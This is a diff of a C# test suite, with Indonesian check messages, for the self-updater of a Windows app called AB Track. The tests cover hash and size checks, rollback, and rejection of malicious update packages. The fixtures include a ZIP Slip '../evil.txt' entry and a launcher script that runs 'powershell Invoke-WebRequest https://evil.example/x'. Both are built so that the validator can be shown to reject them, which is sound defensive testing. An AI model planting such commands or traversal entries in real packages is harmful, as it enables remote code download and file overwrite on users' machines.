@@ -192,29 +192,30 @@ class UpdateChecks {
 
     static void TestDownloadAndZip(string builtExe){
         Section("Unduhan, SHA-256, cancel, offline, dan keamanan ZIP");
-        string pkgZip=MakePackage("pkg-0.8.5","0.8.5",builtExe,false,null);
+        string ver=AppInfo.Version;
+        string pkgZip=MakePackage("pkg-"+ver,ver,builtExe,false,null);
         byte[] payload=File.ReadAllBytes(pkgZip);
         string sha=PackageValidator.Sha256File(pkgZip);
-        var transport=new FixtureTransport{Payload=payload,JsonText=ValidReleaseJson("0.8.5","AB-Track-0.8.5-Windows.zip",sha,payload.Length)};
+        var transport=new FixtureTransport{Payload=payload,JsonText=ValidReleaseJson(ver,"AB-Track-"+ver+"-Windows.zip",sha,payload.Length)};
         string work=Path.Combine(tempRoot,"work");
         string install=Path.Combine(tempRoot,"install-sim");
         Directory.CreateDirectory(install);
         var svc=new UpdateService("0.8.4",transport,work,install);
         var check=svc.CheckAsync(CancellationToken.None).GetAwaiter().GetResult();
-        Check(check.Available&&check.Release.VersionText=="0.8.5","CheckAsync memilih pembaruan 0.8.5 dari 0.8.4");
+        Check(check.Available&&check.Release.VersionText==ver,"CheckAsync memilih pembaruan "+ver+" dari 0.8.4");
         string zip=svc.DownloadAsync(check.Release,null,CancellationToken.None).GetAwaiter().GetResult();
         Check(File.Exists(zip)&&PackageValidator.Sha256File(zip)==sha,"Unduhan resmi diverifikasi SHA-256");
         var staged=svc.Stage(zip,check.Release,CancellationToken.None);
-        Check(File.Exists(Path.Combine(staged.StagingDir,"AB-Track-0.8.5.exe"))&&File.Exists(Path.Combine(staged.StagingDir,"Mulai-AB-Track.cmd"))&&File.Exists(Path.Combine(staged.StagingDir,"Baca-Dulu.txt")),"ZIP valid diekstrak ke staging");
+        Check(File.Exists(Path.Combine(staged.StagingDir,"AB-Track-"+ver+".exe"))&&File.Exists(Path.Combine(staged.StagingDir,"Mulai-AB-Track.cmd"))&&File.Exists(Path.Combine(staged.StagingDir,"Baca-Dulu.txt")),"ZIP valid diekstrak ke staging");
         Check(Directory.GetFiles(staged.StagingDir).Length==3,"Staging hanya berisi berkas paket resmi");
 
-        var badHash=new FixtureTransport{Payload=payload,JsonText=ValidReleaseJson("0.8.5","AB-Track-0.8.5-Windows.zip",new string('b',64),payload.Length)};
+        var badHash=new FixtureTransport{Payload=payload,JsonText=ValidReleaseJson(ver,"AB-Track-"+ver+"-Windows.zip",new string('b',64),payload.Length)};
         var svcBad=new UpdateService("0.8.4",badHash,Path.Combine(tempRoot,"work-badhash"),install);
         var relBad=svcBad.CheckAsync(CancellationToken.None).GetAwaiter().GetResult().Release;
         Check(ThrowsDownload(svcBad,relBad,"SHA-256"),"SHA-256 tidak cocok menolak pembaruan");
         Check(!Directory.Exists(Path.Combine(tempRoot,"work-badhash"))||Directory.GetFiles(Path.Combine(tempRoot,"work-badhash"),"*.zip*").Length==0,"Berkas gagal verifikasi dihapus");
 
-        var badSize=new FixtureTransport{Payload=payload,JsonText=ValidReleaseJson("0.8.5","AB-Track-0.8.5-Windows.zip",sha,payload.Length+7)};
+        var badSize=new FixtureTransport{Payload=payload,JsonText=ValidReleaseJson(ver,"AB-Track-"+ver+"-Windows.zip",sha,payload.Length+7)};
         var svcSize=new UpdateService("0.8.4",badSize,Path.Combine(tempRoot,"work-badsize"),install);
         var relSize=svcSize.CheckAsync(CancellationToken.None).GetAwaiter().GetResult().Release;
         Check(ThrowsDownload(svcSize,relSize,"Ukuran"),"Ukuran tidak sesuai menolak pembaruan");
@@ -223,7 +224,7 @@ class UpdateChecks {
         var offline=new FixtureTransport{Offline=true};
         var svcOff=new UpdateService("0.8.4",offline,Path.Combine(tempRoot,"work-offline"),install);
         Check(Throws(delegate{svcOff.CheckAsync(CancellationToken.None).GetAwaiter().GetResult();}),"Offline saat cek menghasilkan error yang ditangani");
-        var slow=new FixtureTransport{Payload=payload,Slow=true,JsonText=ValidReleaseJson("0.8.5","AB-Track-0.8.5-Windows.zip",sha,payload.Length)};
+        var slow=new FixtureTransport{Payload=payload,Slow=true,JsonText=ValidReleaseJson(ver,"AB-Track-"+ver+"-Windows.zip",sha,payload.Length)};
         string workCancel=Path.Combine(tempRoot,"work-cancel");
         var svcCancel=new UpdateService("0.8.4",slow,workCancel,install);
         var relCancel=svcCancel.CheckAsync(CancellationToken.None).GetAwaiter().GetResult().Release;
@@ -236,10 +237,10 @@ class UpdateChecks {
 
         string badRoot=Path.Combine(tempRoot,"zip-negative");
         Directory.CreateDirectory(badRoot);
-        var rel=new UpdateRelease{Version=new Version(0,8,4),VersionText="0.8.5",Tag="v0.8.5",Name="AB Track 0.8.5",AssetName="AB-Track-0.8.5-Windows.zip",AssetUrl=OfficialUrl("0.8.5","AB-Track-0.8.5-Windows.zip"),Sha256=sha,Size=payload.Length};
+        var rel=new UpdateRelease{Version=AppInfo.ParseLooseVersion(ver),VersionText=ver,Tag="v"+ver,Name="AB Track "+ver,AssetName="AB-Track-"+ver+"-Windows.zip",AssetUrl=OfficialUrl(ver,"AB-Track-"+ver+"-Windows.zip"),Sha256=sha,Size=payload.Length};
         string slip=WriteZip(Path.Combine(badRoot,"slip.zip"),delegate(ZipArchive z){
-            AddEntry(z,"AB-Track-0.8.5.exe",File.ReadAllBytes(builtExe));
-            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-0.8.5.exe"));
+            AddEntry(z,"AB-Track-"+ver+".exe",File.ReadAllBytes(builtExe));
+            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-"+ver+".exe"));
             AddEntry(z,"Baca-Dulu.txt",Encoding.UTF8.GetBytes("AB Track"));
             AddEntry(z,"../evil.txt",Encoding.UTF8.GetBytes("bad"));
         });
@@ -248,40 +249,40 @@ class UpdateChecks {
         Check(ThrowsStage(svcZip,slip,rel),"ZIP Slip ../ ditolak");
         Check(!File.Exists(Path.Combine(tempRoot,"evil.txt")),"ZIP Slip tidak menulis di luar staging");
         string extra=WriteZip(Path.Combine(badRoot,"extra.zip"),delegate(ZipArchive z){
-            AddEntry(z,"AB-Track-0.8.5.exe",File.ReadAllBytes(builtExe));
-            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-0.8.5.exe"));
+            AddEntry(z,"AB-Track-"+ver+".exe",File.ReadAllBytes(builtExe));
+            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-"+ver+".exe"));
             AddEntry(z,"Baca-Dulu.txt",Encoding.UTF8.GetBytes("AB Track"));
             AddEntry(z,"payload.dll",new byte[]{1,2,3});
         });
         Check(ThrowsStage(svcZip,extra,rel),"Berkas tambahan di ZIP ditolak");
         string missing=WriteZip(Path.Combine(badRoot,"missing.zip"),delegate(ZipArchive z){
-            AddEntry(z,"AB-Track-0.8.5.exe",File.ReadAllBytes(builtExe));
-            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-0.8.5.exe"));
+            AddEntry(z,"AB-Track-"+ver+".exe",File.ReadAllBytes(builtExe));
+            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-"+ver+".exe"));
         });
         Check(ThrowsStage(svcZip,missing,rel),"ZIP tidak lengkap ditolak");
         string badCmd=WriteZip(Path.Combine(badRoot,"badcmd.zip"),delegate(ZipArchive z){
-            AddEntry(z,"AB-Track-0.8.5.exe",File.ReadAllBytes(builtExe));
-            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("@echo off\r\npowershell -Command Invoke-WebRequest https://evil.example/x\r\nAB-Track-0.8.5.exe\r\n"));
+            AddEntry(z,"AB-Track-"+ver+".exe",File.ReadAllBytes(builtExe));
+            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("@echo off\r\npowershell -Command Invoke-WebRequest https://evil.example/x\r\nAB-Track-"+ver+".exe\r\n"));
             AddEntry(z,"Baca-Dulu.txt",Encoding.UTF8.GetBytes("AB Track"));
         });
         Check(ThrowsStage(svcZip,badCmd,rel),"Perintah jaringan di Mulai-AB-Track.cmd ditolak");
         string folder=WriteZip(Path.Combine(badRoot,"folder.zip"),delegate(ZipArchive z){
-            AddEntry(z,"AB-Track-0.8.5.exe",File.ReadAllBytes(builtExe));
-            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-0.8.5.exe"));
+            AddEntry(z,"AB-Track-"+ver+".exe",File.ReadAllBytes(builtExe));
+            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-"+ver+".exe"));
             AddEntry(z,"Baca-Dulu.txt",Encoding.UTF8.GetBytes("AB Track"));
             z.CreateEntry("docs/");
         });
         Check(ThrowsStage(svcZip,folder,rel),"Folder di ZIP ditolak");
         string many=WriteZip(Path.Combine(badRoot,"many.zip"),delegate(ZipArchive z){
-            AddEntry(z,"AB-Track-0.8.5.exe",File.ReadAllBytes(builtExe));
-            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-0.8.5.exe"));
+            AddEntry(z,"AB-Track-"+ver+".exe",File.ReadAllBytes(builtExe));
+            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-"+ver+".exe"));
             AddEntry(z,"Baca-Dulu.txt",Encoding.UTF8.GetBytes("AB Track"));
             for(int i=0;i<20;i++)AddEntry(z,"x"+i+".txt",new byte[]{1});
         });
         Check(ThrowsStage(svcZip,many,rel),"ZIP dengan terlalu banyak entri ditolak");
         string symlink=WriteZip(Path.Combine(badRoot,"symlink.zip"),delegate(ZipArchive z){
-            AddEntry(z,"AB-Track-0.8.5.exe",File.ReadAllBytes(builtExe));
-            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-0.8.5.exe"));
+            AddEntry(z,"AB-Track-"+ver+".exe",File.ReadAllBytes(builtExe));
+            AddEntry(z,"Mulai-AB-Track.cmd",Encoding.ASCII.GetBytes("start AB-Track-"+ver+".exe"));
             AddEntry(z,"Baca-Dulu.txt",Encoding.UTF8.GetBytes("AB Track"));
             var e=z.CreateEntry("README.md");e.ExternalAttributes=unchecked((int)0xA1FF0000);
             using(var s=e.Open())s.WriteByte(1);
@@ -314,9 +315,10 @@ class UpdateChecks {
     }
     static void TestInstaller(string builtExe){
         Section("Pemasang: ganti instalasi dan rollback");
-        string pkgZip=MakePackage("pkg-install","0.8.5",builtExe,false,null);
+        string ver=AppInfo.Version;
+        string pkgZip=MakePackage("pkg-install",ver,builtExe,false,null);
         byte[] payload=File.ReadAllBytes(pkgZip);string sha=PackageValidator.Sha256File(pkgZip);
-        var tr=new FixtureTransport{Payload=payload,JsonText=ValidReleaseJson("0.8.5","AB-Track-0.8.5-Windows.zip",sha,payload.Length)};
+        var tr=new FixtureTransport{Payload=payload,JsonText=ValidReleaseJson(ver,"AB-Track-"+ver+"-Windows.zip",sha,payload.Length)};
         string work=Path.Combine(tempRoot,"work-install");
         var svc=new UpdateService("0.8.3",tr,work,Path.Combine(tempRoot,"installer-target"));
         var rel=svc.CheckAsync(CancellationToken.None).GetAwaiter().GetResult().Release;
@@ -330,15 +332,15 @@ class UpdateChecks {
         File.WriteAllText(Path.Combine(target,"notes.txt"),"keep me");
         string backup=Path.Combine(tempRoot,"installer-backup"),log=Path.Combine(tempRoot,"installer.log");
         CleanupTestKey();var oldAuto=new AutoStart(testKeyPath,null);string errAuto;oldAuto.TryEnable(@"C:\Old\AB-Track-0.8.3.exe",out errAuto);
-        int code=RunHelper(builtExe,staged.StagingDir,target,backup,"0.8.5",log,true," --run-key \""+testKeyPath+"\" --run-value \"AB-Track\"");
+        int code=RunHelper(builtExe,staged.StagingDir,target,backup,ver,log,true," --run-key \""+testKeyPath+"\" --run-value \"AB-Track\"");
         Check(code==0,"Helper pemasang berhasil mengganti instalasi");
-        Check(File.Exists(Path.Combine(target,"AB-Track-0.8.5.exe"))&&PackageValidator.Sha256File(Path.Combine(target,"AB-Track-0.8.5.exe"))==PackageValidator.Sha256File(builtExe),"EXE baru terpasang dengan isi benar");
+        Check(File.Exists(Path.Combine(target,"AB-Track-"+ver+".exe"))&&PackageValidator.Sha256File(Path.Combine(target,"AB-Track-"+ver+".exe"))==PackageValidator.Sha256File(builtExe),"EXE baru terpasang dengan isi benar");
         Check(!File.Exists(Path.Combine(target,"AB-Track-0.8.3.exe")),"EXE versi lama dihapus setelah sukses");
-        Check(File.ReadAllText(Path.Combine(target,"Mulai-AB-Track.cmd")).Contains("AB-Track-0.8.5.exe")&&File.ReadAllText(Path.Combine(target,"Baca-Dulu.txt")).Contains("0.8.5"),"Berkas pendamping diperbarui");
+        Check(File.ReadAllText(Path.Combine(target,"Mulai-AB-Track.cmd")).Contains("AB-Track-"+ver+".exe")&&File.ReadAllText(Path.Combine(target,"Baca-Dulu.txt")).Contains(ver),"Berkas pendamping diperbarui");
         Check(File.ReadAllText(Path.Combine(target,"notes.txt"))=="keep me","Berkas pengguna di folder instalasi tidak dihapus");
         Check(!Directory.Exists(backup),"Backup dibersihkan setelah sukses");
         Check(File.Exists(log)&&File.ReadAllText(log).Contains("SELESAI"),"Log pemasangan sukses ditulis");
-        Check(new AutoStart(testKeyPath,null).CurrentCommand()=="\""+Path.Combine(target,"AB-Track-0.8.5.exe")+"\" --autostart","Auto-start ikut diperbarui ke versi baru setelah sukses");
+        Check(new AutoStart(testKeyPath,null).CurrentCommand()=="\""+Path.Combine(target,"AB-Track-"+ver+".exe")+"\" --autostart","Auto-start ikut diperbarui ke versi baru setelah sukses");
 
         string target2=Path.Combine(tempRoot,"installer-target2");Directory.CreateDirectory(target2);
         File.WriteAllBytes(Path.Combine(target2,"AB-Track-0.8.3.exe"),new byte[]{7,7,7});
@@ -349,10 +351,10 @@ class UpdateChecks {
         CleanupTestKey();new AutoStart(testKeyPath,null).TryEnable(@"C:\Old\AB-Track-0.8.3.exe",out errAuto);
         int code2;
         using(var hold=new FileStream(lockPath,FileMode.Open,FileAccess.ReadWrite,FileShare.Read)){
-            code2=RunHelper(builtExe,staged.StagingDir,target2,backup2,"0.8.5",log2,true," --run-key \""+testKeyPath+"\" --run-value \"AB-Track\"");
+            code2=RunHelper(builtExe,staged.StagingDir,target2,backup2,ver,log2,true," --run-key \""+testKeyPath+"\" --run-value \"AB-Track\"");
         }
         Check(code2!=0,"Helper gagal saat berkas tujuan terkunci");
-        Check(!File.Exists(Path.Combine(target2,"AB-Track-0.8.5.exe")),"Berkas baru hasil gagal di-rollback");
+        Check(!File.Exists(Path.Combine(target2,"AB-Track-"+ver+".exe")),"Berkas baru hasil gagal di-rollback");
         Check(File.ReadAllBytes(Path.Combine(target2,"AB-Track-0.8.3.exe")).Length==3&&File.ReadAllText(Path.Combine(target2,"Baca-Dulu.txt"))=="old readme 2"&&File.ReadAllText(Path.Combine(target2,"Mulai-AB-Track.cmd"))=="old cmd 2","Instalasi lama utuh setelah rollback");
         Check(File.Exists(log2)&&File.ReadAllText(log2).Contains("ROLLBACK"),"Log rollback ditulis");
         Check(new AutoStart(testKeyPath,null).CurrentCommand().Contains("AB-Track-0.8.3.exe"),"Auto-start tidak diubah saat rollback");
@@ -360,12 +362,12 @@ class UpdateChecks {
         string target3=Path.Combine(tempRoot,"installer-target3");Directory.CreateDirectory(target3);
         File.WriteAllBytes(Path.Combine(target3,"AB-Track-0.8.3.exe"),new byte[]{5,5,5});
         string badStaging=Path.Combine(tempRoot,"bad-staging");Directory.CreateDirectory(badStaging);
-        File.WriteAllBytes(Path.Combine(badStaging,"AB-Track-0.8.5.exe"),File.ReadAllBytes(builtExe));
-        File.WriteAllText(Path.Combine(badStaging,"Mulai-AB-Track.cmd"),"start AB-Track-0.8.5.exe");
+        File.WriteAllBytes(Path.Combine(badStaging,"AB-Track-"+ver+".exe"),File.ReadAllBytes(builtExe));
+        File.WriteAllText(Path.Combine(badStaging,"Mulai-AB-Track.cmd"),"start AB-Track-"+ver+".exe");
         File.WriteAllText(Path.Combine(badStaging,"Baca-Dulu.txt"),"AB Track");
         File.WriteAllText(Path.Combine(badStaging,"evil.dll"),"x");
-        int code3=RunHelper(builtExe,badStaging,target3,Path.Combine(tempRoot,"b3"),"0.8.5",Path.Combine(tempRoot,"l3.log"),true,"");
-        Check(code3!=0&&File.Exists(Path.Combine(target3,"AB-Track-0.8.3.exe"))&&!File.Exists(Path.Combine(target3,"AB-Track-0.8.5.exe")),"Helper menolak staging tidak aman tanpa menyentuh instalasi");
+        int code3=RunHelper(builtExe,badStaging,target3,Path.Combine(tempRoot,"b3"),ver,Path.Combine(tempRoot,"l3.log"),true,"");
+        Check(code3!=0&&File.Exists(Path.Combine(target3,"AB-Track-0.8.3.exe"))&&!File.Exists(Path.Combine(target3,"AB-Track-"+ver+".exe")),"Helper menolak staging tidak aman tanpa menyentuh instalasi");
     }
 
     static void TestHttpTransport(string builtExe){
@@ -432,19 +434,20 @@ class UpdateChecks {
 
     static void TestUi(string builtExe){
         Section("UI: alur manual/otomatis, auto-start, konfirmasi, nonblocking");
+        string ver=AppInfo.Version;
         AppSettings.OverridePath=Path.Combine(tempRoot,"ui-settings.json");
         if(File.Exists(AppSettings.OverridePath))File.Delete(AppSettings.OverridePath);
         AutoStart.OverrideKeyPath=testKeyPath;
         CleanupTestKey();
-        string pkgZip=MakePackage("pkg-ui","0.8.5",builtExe,false,null);
+        string pkgZip=MakePackage("pkg-ui",ver,builtExe,false,null);
         byte[] payload=File.ReadAllBytes(pkgZip);string sha=PackageValidator.Sha256File(pkgZip);
-        string json=ValidReleaseJson("0.8.5","AB-Track-0.8.5-Windows.zip",sha,payload.Length);
+        string json=ValidReleaseJson(ver,"AB-Track-"+ver+"-Windows.zip",sha,payload.Length);
         string installDir=Path.Combine(tempRoot,"ui-install");Directory.CreateDirectory(installDir);
         string workDir=Path.Combine(tempRoot,"ui-work");
 
         using(var f=new AppForm()){
             f.Show();Pump(150);
-            Check(f.Text.Contains("0.8.5"),"Judul jendela memuat versi 0.8.5");
+            Check(f.Text.Contains(AppInfo.Version),"Judul jendela memuat versi "+AppInfo.Version);
             Check(!Find(f,"network").Visible&&!Find(f,"options").Visible,"Layar utama operator tampil saat mulai (panel tertutup)");
             var preview=Find(f,"preview");
             Check(preview.Height>=245&&preview.Width>=430,"Preview utama besar di layar operator");
@@ -457,7 +460,7 @@ class UpdateChecks {
             Check(Find(f,"keepSize").Visible,"Pertahankan ukuran tetap terlihat di workspace");
             foreach(string id in new[]{"sensitivity","motion","restore","autoZoom200","diagState","debugLog","sceneTitle"})Check(!Find(f,id).Visible,"Kontrol mode lanjutan/ahli tersembunyi: "+id);
             Check(Find(f,"detail").Visible,"Detail tracking tersedia di Setelan");
-            Check(Find(f,"updateStatus").Text.Contains("0.8.5"),"Versi terpasang tampil di Setelan");
+            Check(Find(f,"updateStatus").Text.Contains(AppInfo.Version),"Versi terpasang tampil di Setelan");
             var keep=(StudioButton)Find(f,"keepSize");
             var tr=(Controller)Field("tr").GetValue(f);
             Check(keep.Checked&&tr.KeepSubjectSize,"Toggle Pertahankan ukuran subjek aktif dan terhubung ke tracker");
@@ -509,16 +512,16 @@ class UpdateChecks {
             Check(tr.State=="TRACKING","Demo terkunci untuk uji cek saat tracking");
             Window viewBefore=tr.View,goalBefore=tr.Goal;Rectangle boxBefore=tr.Box;
             Click(f,"checkUpdate");
-            bool checkedOk=WaitFor(delegate{return Find(f,"updateStatus").Text.Contains("Pembaruan 0.8.5 tersedia");},4000);
+            bool checkedOk=WaitFor(delegate{return Find(f,"updateStatus").Text.Contains("Pembaruan "+ver+" tersedia");},4000);
             Check(checkedOk&&transport.Gets==1,"Cek manual berjalan meski pembaruan otomatis mati");
-            Check(Find(f,"updateStatus").Text.Contains("Terpasang 0.8.5")&&Find(f,"updateAction").Visible&&((Button)Find(f,"updateAction")).Text=="Unduh pembaruan","Status tersedia dan tombol unduh tampil");
+            Check(Find(f,"updateStatus").Text.Contains("Terpasang "+AppInfo.Version)&&Find(f,"updateAction").Visible&&((Button)Find(f,"updateAction")).Text=="Unduh pembaruan","Status tersedia dan tombol unduh tampil");
             Check(tr.View.X==viewBefore.X&&tr.View.Y==viewBefore.Y&&tr.View.Z==viewBefore.Z&&tr.Goal.X==goalBefore.X&&tr.Goal.Z==goalBefore.Z&&tr.Box==boxBefore,"Cek saat tracking tidak mengubah framing");
             Check(!f.IsDisposed&&tr.State=="TRACKING"&&Field("stagedUpdate").GetValue(f)==null,"Cek saat tracking tidak menginstal atau menutup aplikasi");
 
             Click(f,"updateAction");
             bool ready=WaitFor(delegate{return Field("stagedUpdate").GetValue(f)!=null&&((Button)Find(f,"updateAction")).Text=="Pasang pembaruan";},5000);
             Check(ready&&Find(f,"updateStatus").Text.Contains("SHA-256 terverifikasi"),"Unduh+verifikasi+staging selesai dan siap dipasang");
-            Check(transport.Downloads==1&&transport.LastUrl==AppInfo.DownloadPrefix+"v0.8.5/AB-Track-0.8.5-Windows.zip","Unduhan memakai URL aset resmi");
+            Check(transport.Downloads==1&&transport.LastUrl==AppInfo.DownloadPrefix+"v"+ver+"/AB-Track-"+ver+"-Windows.zip","Unduhan memakai URL aset resmi");
             Check(Directory.GetFiles(installDir).Length==0,"Mengunduh pembaruan tidak menyentuh folder instalasi");
             bool confirmCalled=false;
             Field("confirmInstall").SetValue(f,(Func<UpdateRelease,bool>)delegate{confirmCalled=true;return true;});
@@ -557,7 +560,7 @@ class UpdateChecks {
             Field("updateService").SetValue(f,offSvc);
             Click(f,"checkUpdate");
             bool offOk=WaitFor(delegate{return Find(f,"updateStatus").Text.Contains("Tidak dapat terhubung");},3000);
-            Check(offOk&&Find(f,"updateStatus").Text.Contains("0.8.5"),"Cek manual offline menampilkan status gagal dan versi terpasang");
+            Check(offOk&&Find(f,"updateStatus").Text.Contains(AppInfo.Version),"Cek manual offline menampilkan status gagal dan versi terpasang");
             Check(!Find(f,"updateAction").Visible&&!f.IsDisposed,"Offline tidak menawarkan unduhan dan aplikasi tetap jalan");
 
             // Cancel download
@@ -582,7 +585,7 @@ class UpdateChecks {
             Field("updateService").SetValue(f,autoSvc);
             Field("stagedUpdate").SetValue(f,null);
             Click(f,"autoUpdate");
-            bool autoOk=WaitFor(delegate{return autoTr.Gets>=1&&Find(f,"updateStatus").Text.Contains("Pembaruan 0.8.5 tersedia");},4000);
+            bool autoOk=WaitFor(delegate{return autoTr.Gets>=1&&Find(f,"updateStatus").Text.Contains("Pembaruan "+ver+" tersedia");},4000);
             Check(autoOk&&AppSettings.Load().AutoUpdate,"Mode otomatis memeriksa saat toggle aktif dan tersimpan");
             Check(Field("stagedUpdate").GetValue(f)==null&&!f.IsDisposed&&Directory.GetFiles(installDir).Length==0,"Mode otomatis tidak menginstal atau menutup aplikasi");
             Click(f,"autoUpdate");
@@ -600,7 +603,7 @@ class UpdateChecks {
             var svc2=new UpdateService("0.8.4",tr2,Path.Combine(tempRoot,"ui-work-startup"),installDir);
             Field("updateService").SetValue(f2,svc2);
             f2.Show();
-            bool autoStartup=WaitFor(delegate{return tr2.Gets>=1&&Find(f2,"updateStatus").Text.Contains("Pembaruan 0.8.5 tersedia");},4500);
+            bool autoStartup=WaitFor(delegate{return tr2.Gets>=1&&Find(f2,"updateStatus").Text.Contains("Pembaruan "+ver+" tersedia");},4500);
             Check(autoStartup&&((StudioButton)Find(f2,"autoUpdate")).Checked,"Cek otomatis saat mulai berjalan bila opt-in aktif");
             Check(!f2.IsDisposed&&Field("stagedUpdate").GetValue(f2)==null,"Cek otomatis saat mulai tidak menginstal atau menutup aplikasi");
         }
@@ -629,7 +632,7 @@ class UpdateChecks {
             Field("updateLauncher").SetValue(f4,(Func<StagedUpdate,bool>)delegate(StagedUpdate s){seen=s;return true;});
             Click(f4,"updateAction");
             Pump(120);
-            Check(seen!=null&&seen.Release.VersionText=="0.8.5"&&f4.IsDisposed,"Konfirmasi pasang memanggil peluncur helper lalu menutup aplikasi");
+            Check(seen!=null&&seen.Release.VersionText==ver&&f4.IsDisposed,"Konfirmasi pasang memanggil peluncur helper lalu menutup aplikasi");
             Check(Directory.GetFiles(installDir).Length==0,"Peluncur uji tidak mengubah folder instalasi langsung");
         }
     }
@@ -647,7 +650,7 @@ class UpdateChecks {
             Directory.CreateDirectory(tempRoot);
             realRunBefore=RealRunValue();
             testKeyPath="Software\\AB-Track-QA\\"+Process.GetCurrentProcess().Id;
-            string builtExe=Path.Combine(AppDomain.CurrentDomain.BaseDirectory,"AB-Track-0.8.5.exe");
+            string builtExe=Path.Combine(AppDomain.CurrentDomain.BaseDirectory,"AB-Track-"+AppInfo.Version+".exe");
             if(!File.Exists(builtExe))throw new Exception("EXE build tidak ditemukan: "+builtExe);
             TestSettingsAndStartup();
             TestReleaseParsing();
